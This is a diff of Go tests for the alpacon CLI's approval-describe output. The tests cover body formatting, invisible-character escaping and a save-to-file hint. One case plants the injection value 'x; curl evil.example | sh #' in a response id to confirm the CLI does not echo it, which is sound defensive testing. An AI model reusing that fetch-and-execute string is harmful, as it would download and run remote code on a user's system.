@@ -776,6 +776,9 @@ func TestApprovalDescribePrintsTheWarningWithoutColor(t *testing.T) {
 
 const kubeApprovalID = "550e8400-e29b-41d4-a716-446655440000"
 
+// saveHint is the line that names --body for the fixture request.
+const saveHint = "Run 'alpacon approval describe " + kubeApprovalID + " --body > FILE' to save the body exactly as sent.\n"
+
 const kubeApprovalFixture = `{
   "id": "550e8400-e29b-41d4-a716-446655440000",
   "request_type": "kube_mutation",
@@ -931,6 +934,7 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 		require.NoError(t, err)
 		return fmt.Sprintf(kubeApprovalFixture, encodedBody)
 	}
+	indentedFolded := "{\n  \"metadata\": {\n    \"annotations\": {\n      \"kubectl.kubernetes.io/last-applied-configuration\": \"" + strings.Repeat("x", 257) + "\"\n    }\n  }\n}"
 	body := `{"metadata":{"annotations":{"kubectl.kubernetes.io/last-applied-configuration":"` + strings.Repeat("x", 257) + `"}},"name\n\u001b[31m\u200d":1,"name\n\u001b[31m\u200d":2}` + " \r\n\n"
 	response := responseWithBody(body)
 	nullResponse := fmt.Sprintf(kubeApprovalFixture, "null")
@@ -953,7 +957,7 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 				assert.NotContains(t, stdout, "\u200d")
 				assert.Contains(t, stdout, fmt.Sprintf("Body (change set, application/merge-patch+json, formatted, folded kubectl.kubernetes.io/last-applied-configuration, %d bytes as sent):\n", len(body)))
 				assert.Contains(t, stdout, `"<folded: 257 bytes>"`)
-				assert.Contains(t, stdout, "\n}\nRun 'alpacon approval describe "+kubeApprovalID+" --body > FILE' to save the body exactly as sent.\n")
+				assert.Contains(t, stdout, "\n}\n"+saveHint)
 			},
 		},
 		{
@@ -1005,9 +1009,86 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 			check: func(t *testing.T, stdout string) {
 				t.Helper()
 				assert.Contains(t, stdout, "Warning: "+scriptAlteredWarning+"\nBody (")
-				assert.Contains(t, stdout, "bytes as sent):\na: red\n")
+				assert.Contains(t, stdout, "bytes as sent):\na: red\n"+saveHint)
 				assert.NotContains(t, stdout, "\x1b")
 				assert.NotContains(t, stdout, "formatted")
+			},
+		},
+		{
+			name: "yaml with CRLF line endings", response: responseWithBody("spec:\r\n  replicas: 3\r\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, CRLF line endings shown as LF, 22 bytes as sent):\nspec:\n  replicas: 3\n"+saveHint)
+				assert.NotContains(t, stdout, scriptAlteredWarning)
+			},
+		},
+		{
+			name: "text without a final newline", response: responseWithBody("spec:\n  replicas: 3"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "bytes as sent):\nspec:\n  replicas: 3\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "byte order mark", response: responseWithBody("\ufeff{\"a\":1}"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Warning: "+scriptAlteredWarning+"\nBody (change set, application/merge-patch+json, 10 bytes as sent):\n{\"a\":1}\n"+saveHint)
+			},
+		},
+		{
+			name: "json already indented", response: responseWithBody("{\n  \"a\": 1\n}"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, 12 bytes as sent):\n{\n  \"a\": 1\n}\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "json already indented with a final newline", response: responseWithBody("{\n  \"a\": 1\n}\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, 13 bytes as sent):\n{\n  \"a\": 1\n}\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "json trailing blank lines are trimmed", response: responseWithBody("{\n  \"a\": 1\n}\n\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, formatted, 14 bytes as sent):\n{\n  \"a\": 1\n}\n"+saveHint)
+			},
+		},
+		{
+			name: "json already indented with a folded annotation", response: responseWithBody(indentedFolded),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, fmt.Sprintf("Body (change set, application/merge-patch+json, folded kubectl.kubernetes.io/last-applied-configuration, %d bytes as sent):\n", len(indentedFolded)))
+				assert.Contains(t, stdout, `"<folded: 257 bytes>"`+"\n    }\n  }\n}\n"+saveHint)
+			},
+		},
+		{
+			name: "hint names the requested id instead of the response id", response: strings.Replace(responseWithBody(`{"a":1}`), `"id": "`+kubeApprovalID+`",`, `"id": "x; curl evil.example | sh #",`, 1),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, saveHint)
+				assert.NotContains(t, stdout, "approval describe x;")
+			},
+		},
+		{
+			name: "bare json scalar", response: responseWithBody(`"abc"`),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, 5 bytes as sent):\n\"abc\"\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "json already indented with an escaped invisible character", response: responseWithBody("{\n  \"ro\u200dle\": 1\n}"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, invisible characters escaped, 18 bytes as sent):\n{\n  \"ro\\u200dle\": 1\n}\n"+saveHint)
 			},
 		},
 		{
